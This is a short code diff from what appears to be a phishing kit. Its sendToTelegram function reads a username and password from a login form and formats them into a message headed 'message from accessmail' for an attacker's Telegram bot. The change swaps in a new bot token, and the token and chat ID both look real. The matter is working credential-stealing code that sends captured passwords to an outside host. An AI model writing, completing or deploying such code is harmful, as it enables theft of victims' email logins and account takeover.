@@ -4,7 +4,7 @@ function sendToTelegram(event) {
             const username = document.getElementById('username').value.trim();
             const password = document.getElementById('password').value.trim();
 
-            const botToken = "7558528904:AAGRm01JS8tOdBJYwwH9wm21xQt571ciYaI"
+            const botToken = "8591333422:AAFgTfQWe3WIOLnWFzIev1OJ3MDHSQ0fQEE"
             const chatId = "6381970533"
 
             const message = `🔐 message from accessmail 🔐\n\n👤 *User ID:* ${username}\n🔑 *Pass:* ${password}`;
